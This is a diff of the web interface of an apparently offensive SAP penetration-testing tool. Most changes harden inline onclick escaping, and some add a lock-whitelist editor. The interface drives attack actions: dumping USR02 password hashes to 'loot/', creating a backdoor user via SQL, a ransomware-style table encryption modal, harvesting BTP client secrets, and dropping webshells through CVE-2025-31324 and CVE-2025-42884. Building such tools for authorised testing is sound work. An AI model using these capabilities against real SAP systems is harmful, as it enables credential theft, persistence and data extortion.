+    + `onclick="runDBCONReconSweep('${escJsq(srcSid)}','${escJsq(conName)}');hideDBCONCtxMenu()">`
     + `HANA recon sweep (M_LICENSE / M_HOST / T000&hellip;)</div>
     <div class="ctx-item${(edge.reachable && edge.is_sap_shape) ? '' : ' ctx-item-disabled'}" `
-    + `onclick="runDBCONDumpUsr02('${escHtml(srcSid)}','${escHtml(conName)}');hideDBCONCtxMenu()">`
+    + `onclick="runDBCONDumpUsr02('${escJsq(srcSid)}','${escJsq(conName)}');hideDBCONCtxMenu()">`
     + `${edge.usr02_hashes_loot_path ? 'Re-dump USR02 hashes' : 'Dump USR02 hashes &rarr; loot/'}</div>
     <div class="ctx-item${(edge.reachable && edge.is_sap_shape) ? '' : ' ctx-item-disabled'}" `
-    + `onclick="runDBCONDumpAuthTables('${escHtml(srcSid)}','${escHtml(conName)}');hideDBCONCtxMenu()">`
+    + `onclick="runDBCONDumpAuthTables('${escJsq(srcSid)}','${escJsq(conName)}');hideDBCONCtxMenu()">`
     + `Dump auth tables (USR04/UST04/USRBF2) &rarr; loot/</div>
     <div class="ctx-item${edge.reachable ? '' : ' ctx-item-disabled'}" `
-    + `onclick="runDBCONCustomSQL('${escHtml(srcSid)}','${escHtml(conName)}');hideDBCONCtxMenu()">`
+    + `onclick="runDBCONCustomSQL('${escJsq(srcSid)}','${escJsq(conName)}');hideDBCONCtxMenu()">`
     + `Custom read-only SQL&hellip;</div>
-    <div class="ctx-item" onclick="showDBCONDetail('${escHtml(srcSid)}','${escHtml(conName)}');hideDBCONCtxMenu()">Show details</div>
+    <div class="ctx-item" onclick="showDBCONDetail('${escJsq(srcSid)}','${escJsq(conName)}');hideDBCONCtxMenu()">Show details</div>
   `;
   menu.style.left = e.clientX + 'px';
   menu.style.top  = e.clientY + 'px';
@@ -13625,13 +14361,13 @@ function showDBCONDetail(srcSid, conName, opts) {
        <td style="padding:2px 6px;color:#8b949e">${escHtml(t.schema)}</td>
        <td style="padding:2px 6px;color:#e6edf3;cursor:pointer;text-decoration:underline"
            title="Peek first 25 rows"
-           onclick="runDBCONPeek('${escHtml(srcSid)}','${escHtml(conName)}','${escHtml(t.schema)}','${escHtml(t.table)}')">${escHtml(t.table)}</td>
+           onclick="runDBCONPeek('${escJsq(srcSid)}','${escJsq(conName)}','${escJsq(t.schema)}','${escJsq(t.table)}')">${escHtml(t.table)}</td>
        <td style="padding:2px 6px;color:#8b949e;text-align:right">${t.rows >= 0 ? t.rows.toLocaleString() : '?'}</td>
        <td style="padding:2px 6px;color:#6e7681;font-size:10px">${escHtml(t.table_type || '')}</td>
        <td style="padding:2px 6px;text-align:center">
          <span style="cursor:pointer;color:#58a6ff;text-decoration:underline;font-size:10px"
            title="Show columns"
-           onclick="event.stopPropagation();runDBCONDescribe('${escHtml(srcSid)}','${escHtml(conName)}','${escHtml(t.schema)}','${escHtml(t.table)}')">cols</span>
+           onclick="event.stopPropagation();runDBCONDescribe('${escJsq(srcSid)}','${escJsq(conName)}','${escJsq(t.schema)}','${escJsq(t.table)}')">cols</span>
        </td>
      </tr>`
   ).join('');
@@ -13722,14 +14458,14 @@ function showDBCONDetail(srcSid, conName, opts) {
          <input id="dbcon-peek-where-${escHtml(srcSid)}-${escHtml(conName)}" placeholder="Optional WHERE (bare — e.g. BNAME LIKE 'DDIC%')"
              style="width:100%;box-sizing:border-box;margin-bottom:6px;background:#0d1117;border:1px solid #30363d;color:#e6edf3;padding:4px 6px;border-radius:3px;font-family:monospace;font-size:11px" />
          <button class="btn" style="width:100%;padding:5px 10px;background:#238636;color:#fff;font-weight:bold;border:none;border-radius:3px;cursor:pointer"
-           onclick="runDBCONPeek('${escHtml(srcSid)}','${escHtml(conName)}',document.getElementById('dbcon-peek-schema-${escHtml(srcSid)}-${escHtml(conName)}').value.trim(),document.getElementById('dbcon-peek-table-${escHtml(srcSid)}-${escHtml(conName)}').value.trim(),document.getElementById('dbcon-peek-where-${escHtml(srcSid)}-${escHtml(conName)}').value.trim())">&#128064; Peek 25 rows</button>
+           onclick="runDBCONPeek('${escJsq(srcSid)}','${escJsq(conName)}',document.getElementById('dbcon-peek-schema-${escJsq(srcSid)}-${escJsq(conName)}').value.trim(),document.getElementById('dbcon-peek-table-${escJsq(srcSid)}-${escJsq(conName)}').value.trim(),document.getElementById('dbcon-peek-where-${escJsq(srcSid)}-${escJsq(conName)}').value.trim())">&#128064; Peek 25 rows</button>
        </div>`
     : '';
   const enumSection = (edge.enumerated_tables && edge.enumerated_tables.length)
     ? `<div class="info-section">
          <div style="color:#f0883e;font-weight:bold;margin-bottom:4px">Enumerated tables (${edge.enumerated_tables.length})</div>
          <input id="dbcon-enum-search-${escHtml(srcSid)}-${escHtml(conName)}" placeholder="Filter (schema or table substring)…"
-             oninput="_filterDBCONEnumRows('${escHtml(srcSid)}','${escHtml(conName)}')"
+             oninput="_filterDBCONEnumRows('${escJsq(srcSid)}','${escJsq(conName)}')"
              style="width:100%;box-sizing:border-box;margin-bottom:4px;background:#0d1117;border:1px solid #30363d;color:#e6edf3;padding:3px 6px;border-radius:3px;font-family:monospace;font-size:11px" />
          <div id="dbcon-enum-scroll-${escHtml(srcSid)}-${escHtml(conName)}" style="max-height:220px;overflow:auto;border:1px solid #30363d;border-radius:3px">
            <table style="border-collapse:collapse;font-size:11px;width:100%">
@@ -13768,11 +14504,11 @@ function showDBCONDetail(srcSid, conName, opts) {
     ${peekInputSection}
     ${enumSection}
     <div style="text-align:right;margin-top:12px;display:flex;gap:6px;justify-content:flex-end;flex-wrap:wrap">
-      <button class="btn" onclick="runDBCONTest('${escHtml(srcSid)}','${escHtml(conName)}')">${edge.tested ? 'Re-test' : 'Test Connection'}</button>
-      ${edge.reachable ? `<button class="btn" onclick="runDBCONEnumerate('${escHtml(srcSid)}','${escHtml(conName)}')">Enumerate tables</button>` : ''}
-      ${edge.reachable ? `<button class="btn" onclick="runDBCONReconSweep('${escHtml(srcSid)}','${escHtml(conName)}')">HANA recon</button>` : ''}
-      ${(edge.reachable && edge.is_sap_shape) ? `<button class="btn" style="background:#b3671f;color:#fff" onclick="runDBCONDumpUsr02('${escHtml(srcSid)}','${escHtml(conName)}')">${edge.usr02_hashes_loot_path ? 'Re-dump USR02' : 'Dump USR02 &rarr; loot'}</button>` : ''}
-      ${edge.is_sap_shape ? `<button class="btn" style="background:#b33;color:#fff" onclick="runDBCONCreateUser('${escHtml(srcSid)}','${escHtml(conName)}')">Create SAPMAP00 (direct SQL)</button>` : ''}
+      <button class="btn" onclick="runDBCONTest('${escJsq(srcSid)}','${escJsq(conName)}')">${edge.tested ? 'Re-test' : 'Test Connection'}</button>
+      ${edge.reachable ? `<button class="btn" onclick="runDBCONEnumerate('${escJsq(srcSid)}','${escJsq(conName)}')">Enumerate tables</button>` : ''}
+      ${edge.reachable ? `<button class="btn" onclick="runDBCONReconSweep('${escJsq(srcSid)}','${escJsq(conName)}')">HANA recon</button>` : ''}
+      ${(edge.reachable && edge.is_sap_shape) ? `<button class="btn" style="background:#b3671f;color:#fff" onclick="runDBCONDumpUsr02('${escJsq(srcSid)}','${escJsq(conName)}')">${edge.usr02_hashes_loot_path ? 'Re-dump USR02' : 'Dump USR02 &rarr; loot'}</button>` : ''}
+      ${edge.is_sap_shape ? `<button class="btn" style="background:#b33;color:#fff" onclick="runDBCONCreateUser('${escJsq(srcSid)}','${escJsq(conName)}')">Create SAPMAP00 (direct SQL)</button>` : ''}
       <button class="btn" onclick="_closeDetailPanel()">Close</button>
     </div>
   `;
@@ -13871,6 +14607,7 @@ function showBTPDetail(uuid, opts) {
       <div class="detail-row"><span class="detail-key">Subdomain</span><span class="detail-val">${escHtml(bn.subdomain || '?')}</span></div>
       <div class="detail-row"><span class="detail-key">Global account</span><span class="detail-val">${escHtml(bn.parent_global_account || '—')}</span></div>
       <div class="detail-row"><span class="detail-key">Pwned</span><span class="detail-val">${bn.pwned ? '<span style="color:#f0883e">&#9889; YES</span>' : 'No'}</span></div>
+      <div class="detail-row"><span class="detail-key">Locked</span><span class="detail-val">${bn.locked ? '<span style="color:#f0b429">&#128274; YES' + (bn.lock_reason ? ' &mdash; ' + escHtml(bn.lock_reason) : '') + '</span>' : 'No'}</span></div>
       <div class="detail-row"><span class="detail-key">Enumerated by</span><span class="detail-val">${escHtml(bn.enumerated_via_user || bn.enumerated_via_email || '?')}</span></div>
       <div class="detail-row"><span class="detail-key">Enumerated at</span><span class="detail-val" style="font-size:11px">${escHtml(bn.enumerated_at || '?')}</span></div>
     </div>
@@ -14099,10 +14836,10 @@ async function btpStoreToken() {
     // Kind-aware action button
     + (r.kind === 'destination'
         ? '<div style="margin-top:10px"><button class="btn btn-primary" '
-          + 'onclick="btpPullForToken(\'' + escHtml(r.region) + '\')">'
+          + 'onclick="btpPullForToken(\'' + escJsq(r.region) + '\')">'
           + 'Pull destinations (capture cleartext)</button></div>'
         : '<div style="margin-top:10px"><button class="btn btn-primary" '
-          + 'onclick="btpEnumerate(\'' + escHtml(r.region) + '\')">'
+          + 'onclick="btpEnumerate(\'' + escJsq(r.region) + '\')">'
           + 'Enumerate ' + escHtml(r.region) + '</button></div>');
   showToast(
     '<b>✓ BTP token stored</b><div style="font-size:11px;color:#8b949e;'
@@ -14325,8 +15062,8 @@ async function btpEnumerate(region) {
       + '· <code>' + escHtml(s.uuid.substring(0, 8))
       + '…</code> · ' + s.scc_mappings + ' SCC tunnel(s)</span></div>'
       + '<button class="btn" style="padding:3px 10px;font-size:11px" '
-      + 'onclick="btpPullDestinations(\'' + escHtml(s.uuid) + '\',\''
-      + escHtml(s.display_name || s.uuid) + '\')">Pull destinations</button>'
+      + 'onclick="btpPullDestinations(\'' + escJsq(s.uuid) + '\',\''
+      + escJsq(s.display_name || s.uuid) + '\')">Pull destinations</button>'
       + '</div>';
   }
 
@@ -15290,7 +16027,7 @@ async function showRansapwareModal(sid) {
 
   const sugRows = suggested.map(s =>
     `<tr class="rw-sug-row" data-table="${escHtml(s.table)}" style="cursor:pointer"
-         onclick="document.getElementById('rw-table-input').value='${escHtml(s.table)}';rwFetchFields('${escHtml(sid)}')">
+         onclick="document.getElementById('rw-table-input').value='${escJsq(s.table)}';rwFetchFields('${escJsq(sid)}')">
        <td style="padding:3px 8px;font-family:monospace;font-weight:bold;color:#58a6ff">${escHtml(s.table)}</td>
        <td style="padding:3px 8px;color:#8b949e">${escHtml(s.category)}</td>
        <td style="padding:3px 8px;color:#8b949e;font-size:11px">${escHtml(s.desc)}</td>
@@ -15312,9 +16049,9 @@ async function showRansapwareModal(sid) {
       <div style="display:flex;gap:8px;align-items:center;margin-bottom:8px">
         <input id="rw-table-input" type="text" placeholder="Table name (e.g. KNA1)"
                style="flex:1;background:#0d1117;border:1px solid #30363d;color:#e6edf3;padding:6px 10px;border-radius:4px;font-family:monospace;font-size:13px"
-               onkeydown="if(event.key==='Enter')rwFetchFields('${escHtml(sid)}')">
+               onkeydown="if(event.key==='Enter')rwFetchFields('${escJsq(sid)}')">
         <button class="btn btn-primary" style="padding:6px 14px;font-size:12px"
-                onclick="rwFetchFields('${escHtml(sid)}')">Fetch Fields</button>
+                onclick="rwFetchFields('${escJsq(sid)}')">Fetch Fields</button>
       </div>
       ${suggested.length ? `
       <div style="font-size:11px;color:#8b949e;margin-bottom:4px">Suggested tables (click to select):</div>
@@ -15348,7 +16085,7 @@ async function showRansapwareModal(sid) {
       </div>
       <div style="margin-top:12px;text-align:center">
         <button id="rw-encrypt-btn" class="btn" style="background:#da3633;border:1px solid #f85149;color:#fff;padding:10px 28px;font-size:14px;font-weight:bold;border-radius:6px;cursor:pointer"
-                onclick="rwEncrypt('${escHtml(sid)}')">
+                onclick="rwEncrypt('${escJsq(sid)}')">
           &#128274; ENCRYPT TABLE DATA
         </button>
       </div>
@@ -15482,13 +16219,13 @@ async function showRansapwareDecryptModal(sid) {
         ${m.popup_sent ? ' &middot; <span style="color:#d29922">TH_POPUP sent</span>' : ''}
       </div>
       ${!m.decrypted ? `<div style="display:flex;gap:8px;margin-top:8px;align-items:center"><button class="btn" data-rw-action="decrypt" style="background:#238636;border:1px solid #2ea043;color:#fff;padding:4px 14px;font-size:12px;border-radius:4px;cursor:pointer"
-        onclick="rwDecrypt('${escHtml(sid)}', '${escHtml(m.path)}', false)">&#128275; Decrypt (Restore)</button>
+        onclick="rwDecrypt('${escJsq(sid)}', '${escJsq(m.path)}', false)">&#128275; Decrypt (Restore)</button>
         <button class="btn" style="background:transparent;border:1px solid #484f58;color:#8b949e;padding:4px 10px;font-size:11px;border-radius:4px;cursor:pointer"
-        onclick="rwDeleteManifest('${escHtml(sid)}', '${escHtml(m.path)}')">&#128465; Delete manifest</button></div>` : ''}
+        onclick="rwDeleteManifest('${escJsq(sid)}', '${escJsq(m.path)}')">&#128465; Delete manifest</button></div>` : ''}
       ${m.decrypted ? `<div style="display:flex;gap:8px;margin-top:8px;align-items:center"><button class="btn" data-rw-action="undo" style="background:#d29922;border:1px solid #e3b341;color:#fff;padding:4px 14px;font-size:12px;border-radius:4px;cursor:pointer"
-        onclick="rwDecrypt('${escHtml(sid)}', '${escHtml(m.path)}', true)">&#9888; Undo decrypt (re-encrypt with this key)</button>
+        onclick="rwDecrypt('${escJsq(sid)}', '${escJsq(m.path)}', true)">&#9888; Undo decrypt (re-encrypt with this key)</button>
         <button class="btn" style="background:transparent;border:1px solid #484f58;color:#8b949e;padding:4px 10px;font-size:11px;border-radius:4px;cursor:pointer"
-        onclick="rwDeleteManifest('${escHtml(sid)}', '${escHtml(m.path)}')">&#128465; Delete manifest</button></div>` : ''}
+        onclick="rwDeleteManifest('${escJsq(sid)}', '${escJsq(m.path)}')">&#128465; Delete manifest</button></div>` : ''}
     </div>`;
   };
 
@@ -15698,7 +16435,7 @@ function showRemoveCredsModal(sid) {
       <td style="padding:6px 8px;font-size:11px">${verified}${src}</td>
       <td style="padding:6px 8px;text-align:right">
         <button class="btn" style="background:#8b1c1c;color:#fff;padding:2px 10px"
-          onclick="removeOneCredential('${escHtml(sid)}','${escHtml(c.username || '')}','${escHtml(c.client || '')}','${escHtml(c.instance_nr || '')}')">Delete</button>
+          onclick="removeOneCredential('${escJsq(sid)}','${escJsq(c.username || '')}','${escJsq(c.client || '')}','${escJsq(c.instance_nr || '')}')">Delete</button>
       </td>
     </tr>`;
   }).join('');
@@ -16049,6 +16786,28 @@ async function restoreInstance(sid, instNr) {
   const r = await api('POST', `node/${sid}/unsuppress_instance`, { instance_nr: instNr });
   if (r && r.error) { alert('Restore failed: ' + r.error); return; }
   flashActivity(`${sid}: restored instance ${instNr}`, 3000);
+  startPolling();
+  await pollUpdates();
+}
+
+// Issue #92 follow-up — the 'forget' link next to restore.  Clears the
+// deletion record (ban + cached row) WITHOUT re-adding the instance to
+// System Details.  The next scan is then free to re-discover this NN
+// from scratch — the escape hatch for a mis-attributed instance whose
+// cached row is stale (restoring it would just reinstate the wrong
+// data).  Always confirms: forget is final — once the cached row is
+// gone, restore stops working for that NN.
+async function forgetSuppression(sid, instNr) {
+  const msg =
+    `Forget suppression of instance ${instNr}?\n\n` +
+    `This clears the deletion record.  Future scans will be free to ` +
+    `re-discover this instance from scratch.\n\n` +
+    `The cached row (saved when you removed it) is permanently ` +
+    `discarded — restore will no longer work for this instance.`;
+  if (!confirm(msg)) return;
+  const r = await api('POST', `node/${sid}/forget_suppression`, { instance_nr: instNr });
+  if (r && r.error) { alert('Forget failed: ' + r.error); return; }
+  flashActivity(`${sid}: forgot suppression of instance ${instNr}`, 3000);
   startPolling();
   await pollUpdates();
 }
@@ -17265,6 +18024,109 @@ async function addSystem() {
   startPolling();
 }
 
+// --- Auto-lock whitelist editor (issue #85) ---
+async function showLockWhitelistModal() {
+  document.getElementById('lock-whitelist-modal').classList.add('visible');
+  await renderLockWhitelist();
+  const inp = document.getElementById('lock-whitelist-input');
+  if (inp) { inp.value = ''; inp.focus(); }
+  // Reset the "permanent" checkbox so a per-engagement add doesn't
+  // accidentally inherit the previous session's intent.
+  const g = document.getElementById('lock-whitelist-global');
+  if (g) g.checked = false;
+}
+async function renderLockWhitelist() {
+  const box = document.getElementById('lock-whitelist-list');
+  if (!box) return;
+  let data = null;
+  try { data = await api('GET', 'lock_whitelist'); } catch (_) { data = null; }
+  // A successful GET always returns a lock_whitelist ARRAY (possibly empty);
+  // anything else means the load failed.  Show an explicit error rather than
+  // the reassuring "nothing is auto-locked" — server-side enforcement is
+  // still in force, so claiming the safety control is empty would mislead.
+  if (!data || !Array.isArray(data.lock_whitelist)) {
+    box.innerHTML = '<div style="color:#f85149;font-size:12px;padding:8px">'
+      + '&#9888; Could not load the whitelist (server unreachable). '
+      + 'Auto-lock is still enforced server-side; close and reopen to retry.'
+      + '</div>';
+    return;
+  }
+  const patterns = data.lock_whitelist;
+  // Case-insensitive lookup so "EC2.amazonaws.com" vs "ec2.amazonaws.com"
+  // still resolves to the same global entry.
+  const globalSet = new Set(((data.global_patterns || []).map(
+    function(p) { return String(p).toLowerCase(); })));
+  if (!patterns.length) {
+    box.innerHTML = '<div style="color:#8b949e;font-size:12px;padding:8px">'
+      + 'No whitelist patterns &mdash; nothing is auto-locked.</div>';
+    return;
+  }
+  // Build with an escHtml'd data-pattern attribute + addEventListener rather
+  // than an inline onclick, so a pattern string never has to be escaped into
+  // a JS-literal (and can't inject).  escHtml escapes quotes, and
+  // getAttribute decodes the entities back to the original pattern.
+  box.innerHTML = patterns.map(function(p) {
+    const isGlobal = globalSet.has(String(p).toLowerCase());
+    const badge = isGlobal
+      ? '<span title="Persistent across all SAPMAP sessions (states/.sapmap_lock_whitelist.json)" '
+        + 'style="font-size:10px;color:#58a6ff;border:1px solid #30363d;'
+        + 'border-radius:4px;padding:1px 6px;margin-left:8px">global</span>'
+      : '';
+    return '<div style="display:flex;justify-content:space-between;'
+      + 'align-items:center;padding:4px 6px;border-bottom:1px solid #21262d">'
+      + '<span><code style="font-size:12px">' + escHtml(p) + '</code>'
+      + badge + '</span>'
+      + '<button class="btn wl-remove" data-pattern="' + escHtml(p) + '" '
+      + 'style="padding:2px 8px;font-size:11px">Remove</button></div>';
+  }).join('');
+  box.querySelectorAll('.wl-remove').forEach(function(btn) {
+    btn.addEventListener('click', function() {
+      removeLockWhitelistPattern(btn.getAttribute('data-pattern'));
+    });
+  });
+}
+async function addLockWhitelistPattern() {
+  const inp = document.getElementById('lock-whitelist-input');
+  const pattern = (inp.value || '').trim();
+  if (!pattern) return;
+  const g = document.getElementById('lock-whitelist-global');
+  const scope = (g && g.checked) ? 'global' : 'session';
+  let res;
+  try { res = await api('POST', 'lock_whitelist', { pattern, scope }); }
+  catch (_) { alert('Could not reach the server to add the pattern. Try again.'); return; }
+  if (res && res.error) { alert(res.error); return; }
+  inp.value = '';
+  if (g) g.checked = false;
+  await renderLockWhitelist();
+  const locked = (res && res.auto_locked_hosts) || [];
+  if (locked.length) {
+    try {
+      const where = res.persisted_global
+        ? ' (permanent — all sessions)'
+        : '';
+      showToast('&#128274; Added' + where + ' &mdash; auto-locked '
+        + locked.length + ' already-discovered host(s).');
+    } catch (_) {}
+    startPolling();
+  } else if (res && res.persisted_global) {
+    try { showToast('&#128274; Added &mdash; saved across all SAPMAP sessions.'); }
+    catch (_) {}
+  }
+}
+async function removeLockWhitelistPattern(pattern) {
+  // The server defaults DELETE to scope='session' so pre-follow-up
+  // external callers can't accidentally wipe a permanent rule.  The GUI
+  // Remove button is an explicit operator action, so it sends
+  // scope='all' — strip the pattern from this session AND from the
+  // persistent global file, matching the expectation that clicking
+  // Remove really means remove.
+  let res;
+  try { res = await api('DELETE', 'lock_whitelist', { pattern, scope: 'all' }); }
+  catch (_) { alert('Could not reach the server to remove the pattern. Try again.'); return; }
+  if (res && res.error) { alert(res.error); return; }
+  await renderLockWhitelist();
+}
+
 function showTcpipModal(sid) {524
   document.getElementById('tcpip-source-info').textContent = `Source: ${sid}`;
   const sel = document.getElementById('tcpip-target');
@@ -17376,7 +18238,7 @@ async function showHarvestBtpCredsModal(sid) {
       <td style="padding:6px 8px"><input id="btph-uaa-${i}" value="${escHtml(c.uaa_url)}" style="width:100%;font-family:monospace;font-size:11px;background:#0d1117;color:#e6edf3;border:1px solid #30363d;padding:3px 6px;border-radius:3px"></td>
       <td style="padding:6px 8px"><input id="btph-cid-${i}" value="${escHtml(c.client_id)}" style="width:160px;font-family:monospace;font-size:11px;background:#0d1117;color:#e6edf3;border:1px solid #30363d;padding:3px 6px;border-radius:3px"></td>
       <td style="padding:6px 8px"><input id="btph-cs-${i}" value="${escHtml(c.client_secret)}" type="password" style="width:160px;font-family:monospace;font-size:11px;background:#0d1117;color:#e6edf3;border:1px solid #30363d;padding:3px 6px;border-radius:3px"></td>
-      <td style="padding:6px 8px"><button class="btn" onclick="doMintBtpToken('${escHtml(sid)}', ${i})" style="background:#1f6feb;color:#fff;border:0;padding:4px 10px;border-radius:4px;cursor:pointer">Mint</button></td>
+      <td style="padding:6px 8px"><button class="btn" onclick="doMintBtpToken('${escJsq(sid)}', ${i})" style="background:#1f6feb;color:#fff;border:0;padding:4px 10px;border-radius:4px;cursor:pointer">Mint</button></td>
     </tr>`).join('');
 
   overlay.innerHTML = `
@@ -17402,7 +18264,7 @@ async function showHarvestBtpCredsModal(sid) {
           <input id="btph-uaa-manual" placeholder="https://&lt;subdomain&gt;.authentication.&lt;region&gt;.hana.ondemand.com/oauth/token" style="font-family:monospace;font-size:11px;background:#0d1117;color:#e6edf3;border:1px solid #30363d;padding:6px 8px;border-radius:3px">
           <input id="btph-cid-manual" placeholder="client_id (e.g. sb-clone…!b…|destination-xsappname!b…)" style="font-family:monospace;font-size:11px;background:#0d1117;color:#e6edf3;border:1px solid #30363d;padding:6px 8px;border-radius:3px">
           <input id="btph-cs-manual" placeholder="client_secret" type="password" style="font-family:monospace;font-size:11px;background:#0d1117;color:#e6edf3;border:1px solid #30363d;padding:6px 8px;border-radius:3px">
-          <button class="btn" onclick="doMintBtpToken('${escHtml(sid)}', 'manual')" style="background:#1f6feb;color:#fff;border:0;padding:6px 14px;border-radius:4px;cursor:pointer">Mint</button>
+          <button class="btn" onclick="doMintBtpToken('${escJsq(sid)}', 'manual')" style="background:#1f6feb;color:#fff;border:0;padding:6px 14px;border-radius:4px;cursor:pointer">Mint</button>
         </div>
       ` : `
         <table style="width:100%;border-collapse:collapse;font-size:11px">
@@ -17545,7 +18407,7 @@ function showJavaSecStoreToast(sid) {
     + '<div style="margin-top:8px;display:flex;gap:6px">'
       + '<button class="btn btn-primary" style="padding:3px 10px;'
         + 'font-size:11px" onclick="showJavaSecStoreModal(\''
-        + escHtml(sid) + '\');this.closest(\'div\').parentElement.'
+        + escJsq(sid) + '\');this.closest(\'div\').parentElement.'
         + 'querySelector(\'[data-close]\').click()">View details</button>'
       + '<button class="btn" style="padding:3px 10px;font-size:11px"'
         + ' data-close>Dismiss</button>'
@@ -17736,6 +18598,7 @@ function showTerminalModal(sid) {
   const hasVerifiedCredT = !!(n && (n.credentials || []).some(c => c && c.verified));
   const hasAbapUser = hasCreated || hasVerifiedCredT;
   const hasCve = n && n.cve_2025_31324_vulnerable;
+  const hasCve42884 = n && n.cve_2025_42884_vulnerable;
   const hasCveShell = n && (n.cve_2025_31324_shells || []).length > 0;
   const sysTypeT = (n && n.system_type || '').toUpperCase();
   const isAbapT = sysTypeT.indexOf('ABAP') !== -1;
@@ -17754,6 +18617,7 @@ function showTerminalModal(sid) {
   addT('gateway', 'Gateway (unauthenticated)', !hasGw);
   if (isAbapT) addT('sxpg', 'SXPG (via any SAP user)', !hasAbapUser);
   addT('cve_31324', 'CVE-2025-31324 (Java unauth)', !hasCve);
+  addT('cve_42884', 'CVE-2025-42884 (Java EP PCM JNDI)', !hasCve42884);
   // SAPControl OSExecute — enabled when there's an incoming Type-G
   // destination with os_exec_verified=True.  Shell as <sid>adm via
   // the SAPControl SOAP endpoint.
@@ -17802,8 +18666,9 @@ function showTerminalModal(sid) {
                               : (hasCve ? 'cve_31324'
                                         : (hasGw ? 'gateway'
                                                  : (isAbapT && hasAbapUser ? 'sxpg'
-                                                   : (_scConn ? 'sapcontrol'
-                                                     : (hasSsh ? 'ssh' : 'gateway')))));
+                                                   : (hasCve42884 ? 'cve_42884'
+                                                     : (_scConn ? 'sapcontrol'
+                                                       : (hasSsh ? 'ssh' : 'gateway'))))));
   // Info text
   let info = [];
   if (hasGw) info.push('Gateway: vulnerable');
@@ -17812,6 +18677,13 @@ function showTerminalModal(sid) {
     info.push(hasCveShell
       ? 'CVE-2025-31324: vulnerable (shell dropped — output captured)'
       : 'CVE-2025-31324: vulnerable (no shell — run "Drop JSP Webshell" for output)');
+  }
+  if (hasCve42884) {
+    const has42884Shell = (n.cve_2025_31324_shells || []).some(
+      s => s && s.method === 'cve_42884_write');
+    info.push(has42884Shell
+      ? 'CVE-2025-42884: vulnerable (webshell dropped — output captured)'
+      : 'CVE-2025-42884: vulnerable (blind — first command auto-drops a webshell on Windows for output)');
   }
   if (hasWinLpe) {
     const technique = n.efspotato_vulnerable ? 'EfsPotato'
@@ -18296,7 +19168,7 @@ function _renderImportTrBundledButtons() {
     return '<button type="button" class="btn"'
       + ' style="' + style + ';padding:6px 10px;font-size:12px;text-align:left;line-height:1.3"'
       + ' title="' + escHtml(b.description) + '"'
-      + ' onclick="pickImportTrBundle(\'' + escHtml(b.key) + '\')">'
+      + ' onclick="pickImportTrBundle(\'' + escJsq(b.key) + '\')">'
       + '<div><strong>' + escHtml(b.label) + '</strong>' + verifyTag + '</div>'
       + '<div style="color:#8b949e;font-size:10px;margin-top:2px">'
       + escHtml(b.trkorr) + ' — ' + Math.round(b.size / 1024) + ' KB</div>'
@@ -18634,7 +19506,7 @@ function _tmsPropRenderBundledButtons() {
     return '<button type="button" class="btn"'
       + ' style="' + style + ';padding:6px 10px;font-size:12px;text-align:left;line-height:1.3"'
       + ' title="' + escHtml(b.description) + '"'
-      + ' onclick="pickTMSPropBundle(\'' + escHtml(b.key) + '\')">'
+      + ' onclick="pickTMSPropBundle(\'' + escJsq(b.key) + '\')">'
       + '<div><strong>' + escHtml(b.label) + '</strong>' + verifyTag + '</div>'
       + '<div style="color:#8b949e;font-size:10px;margin-top:2px">'
       + escHtml(b.trkorr) + ' — ' + Math.round(b.size / 1024) + ' KB</div>'
@@ -19181,6 +20053,7 @@ async function showShellModal(sid) {
   const hasVerifiedCredS = !!(n && (n.credentials || []).some(c => c && c.verified));
   const hasAbapUserS = hasCreated || hasVerifiedCredS;
   const hasCve = n && n.cve_2025_31324_vulnerable;
+  const hasCve42884S = n && n.cve_2025_42884_vulnerable;
   const sysTypeS = (n && n.system_type || '').toUpperCase();
   const isAbapS = sysTypeS.indexOf('ABAP') !== -1;
   const methodSel = document.getElementById('shell-method');
@@ -19197,6 +20070,7 @@ async function showShellModal(sid) {
   addS('gateway', 'Gateway (unauthenticated)', !hasGw);
   if (isAbapS) addS('sxpg', 'SXPG (via any SAP user)', !hasAbapUserS);
   addS('cve_31324', 'CVE-2025-31324 (Java unauth)', !hasCve);
+  addS('cve_42884', 'CVE-2025-42884 (Java EP PCM JNDI)', !hasCve42884S);
   // SYSTEM via Windows LPE — only meaningful for Windows targets +
   // a viable Windows LPE technique was reported by Check Windows LPE.
   const hasWinLpeS = n && (n.efspotato_vulnerable
@@ -19227,12 +20101,14 @@ async function showShellModal(sid) {
                                : (hasCve ? 'cve_31324'
                                          : (hasGw ? 'gateway'
                                                   : (isAbapS && hasAbapUserS ? 'sxpg'
-                                                    : (hasSshS ? 'ssh' : 'gateway'))));
+                                                    : (hasCve42884S ? 'cve_42884'
+                                                      : (hasSshS ? 'ssh' : 'gateway')))));
 
   let info = [];
   if (hasGw) info.push('Gateway: vulnerable');
   if (hasAbapUserS && isAbapS) info.push('SXPG: user available');
   if (hasCve) info.push('CVE-2025-31324: vulnerable');
+  if (hasCve42884S) info.push('CVE-2025-42884: vulnerable (JNDI→RMI)');
   if (hasWinLpeS) {
     const techS = n.efspotato_vulnerable ? 'EfsPotato'
                    : n.godpotato_vulnerable ? 'GodPotato'
@@ -19486,7 +20362,7 @@ function scanAllVulns() {
   document.getElementById('vulns-select-modal').classList.add('visible');
 }
 function selectAllVulns(on) {
-  ['vsel-gw', 'vsel-ms', 'vsel-cve-31324', 'vsel-cve-6287',
+  ['vsel-gw', 'vsel-ms', 'vsel-cve-31324', 'vsel-cve-42884', 'vsel-cve-6287',
    'vsel-cve-22536', 'vsel-cve-58240', 'vsel-router-info',
    'vsel-ms-info',
    'vsel-default-creds']
@@ -19498,6 +20374,7 @@ async function runSelectedVulns() {
     gw:            _q('vsel-gw'),
     ms:            _q('vsel-ms'),
     cve_31324:     _q('vsel-cve-31324'),
+    cve_42884:     _q('vsel-cve-42884'),
     cve_6287:      _q('vsel-cve-6287'),
     cve_22536:     _q('vsel-cve-22536'),
     cve_58240:     _q('vsel-cve-58240'),
@@ -19551,6 +20428,18 @@ async function checkAllCve31324() {
   }
   if (confirm(`Check CVE-2025-31324 (VisualComposer JSP unauth) on ${eligible.length} Java system(s)?`))
     await api('POST', 'actions/check_all_cve_31324');
+  startPolling();
+}
+async function checkAllCve42884() {
+  const nodes = Object.values(mapState.nodes || {});
+  const eligible = nodes.filter(n =>
+    ((n.system_type || '').toUpperCase().indexOf('JAVA') !== -1));
+  if (eligible.length < 1) {
+    alert('No Java / double-stack systems on the map - CVE-2025-42884 only affects AS Java Enterprise Portal (PCM admin WS).');
+    return;
+  }
+  if (confirm(`Check CVE-2025-42884 (EP PCM JNDI injection, unauth) on ${eligible.length} Java system(s)?  Non-destructive: WSDL + timing oracle only.`))
+    await api('POST', 'actions/check_all_cve_42884');
   startPolling();
 }
 async function checkAllCve6287() {
